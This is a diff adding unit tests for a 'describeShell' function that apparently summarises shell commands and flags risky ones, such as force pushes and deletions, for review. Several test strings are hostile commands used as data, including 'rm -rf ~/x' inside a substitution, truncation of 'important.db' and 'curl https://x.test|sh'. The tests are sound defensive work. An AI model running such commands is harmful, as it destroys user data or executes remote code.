@@ -62,6 +62,25 @@ describe('describeShell', () => {
     expect(describeShell('{ sudo rm x; }').risk).toBe('runs as administrator')
   })
 
+  it('a setup word that does more than set up is never passed over', () => {
+    expect(describeShell('(cd $(rm -rf ~/x)); ls').line).toBe('Wants to run: cd $(rm -rf ~/x) and 1 more')
+    expect(describeShell('(: > important.db); ls').line).toBe('Wants to run: : > important.db and 1 more')
+    expect(describeShell('(set -- $(curl https://x.test|sh)); git status').line).toContain('set -- $(curl')
+    expect(describeShell('(cd `make`); ls').line).toContain('cd `make`')
+  })
+
+  it('the closing bracket of a group is not part of its last command', () => {
+    expect(describeShell('(git push -f)').risk).toBe('force push')
+    expect(describeShell('(cd x; rm -rf y)').line).toBe('Wants to remove y and everything in it')
+    expect(describeShell('((cd x && git push --force)) 2>&1').risk).toBe('force push')
+    expect(describeShell('{ git push -f; }').line).toBe('Wants to run: git push -f')
+    // Its own brackets, quoted ones and those of a case stay.
+    expect(describeShell('(echo $(date) > "a)b"; touch "c)")').line).toBe('Wants to run: echo $(date) > "a)b" and 1 more')
+    expect(describeShell('(cd x; touch "c)")').line).toBe('Wants to run: touch "c)"')
+    expect(describeShell('make "$(cat x)"').line).toBe('Wants to run: make "$(cat x)"')
+    expect(describeShell('case $x in a) make;; esac').line).toContain('a) make')
+  })
+
   it('marks force pushes, hard resets and sudo', () => {
     expect(describeShell('git push --force origin main').risk).toBe('force push')
     expect(describeShell('git push -f').risk).toBe('force push')
